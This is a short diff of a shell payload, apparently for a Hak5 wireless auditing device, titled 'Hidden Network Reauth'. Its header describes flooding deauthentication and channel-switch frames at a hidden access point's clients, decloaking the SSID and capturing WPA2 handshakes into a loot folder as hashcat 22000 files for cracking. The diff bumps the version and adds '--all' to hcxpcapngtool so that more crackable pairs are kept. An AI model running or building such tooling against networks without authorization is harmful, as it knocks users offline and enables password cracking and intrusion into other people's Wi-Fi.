@@ -2,7 +2,7 @@
 # Title: Hidden Network Reauth
 # Author: DaGromflomite
 # Description: For a HIDDEN access point selected in Recon: lock its channel, flood-reauth all clients (deauth / channel-switch / combined) to force a reconnect, capture the association/probe frames that decloak the hidden SSID AND any WPA2 handshake, convert to a hashcat 22000, and report plainly what it got - the decloaked network name and whether a handshake was collected (crackable, partial, or none).
-# Version: 1.2
+# Version: 1.2.1
 #
 # Modeled on Hak5's own /root/payloads/recon/access_point/channel-capture payload:
 #  - target comes from the Recon selection via _RECON_SELECTED_AP_* env vars
@@ -120,10 +120,10 @@ sleep 5
 # ---- stop capture + unlock ----
 cleanup
 
-# ---- convert to hashcat 22000 ----
+# ---- convert to hashcat 22000 (--all: keep late-M2 & all usable pairs, not only "best") ----
 mkdir -p /root/loot/handshakes
 out="/root/loot/handshakes/hidden_reauth-$(date +%Y%m%d-%H%M%S).hc22000"
-hcxpcapngtool -o "$out" "$pcap_file" >/dev/null 2>&1
+hcxpcapngtool --all -o "$out" "$pcap_file" >/dev/null 2>&1
 
 # ---- decloak: pull the hidden SSID the capture revealed for THIS target ----
 # A hidden AP hides its name in beacons, but it leaks in probe responses and in
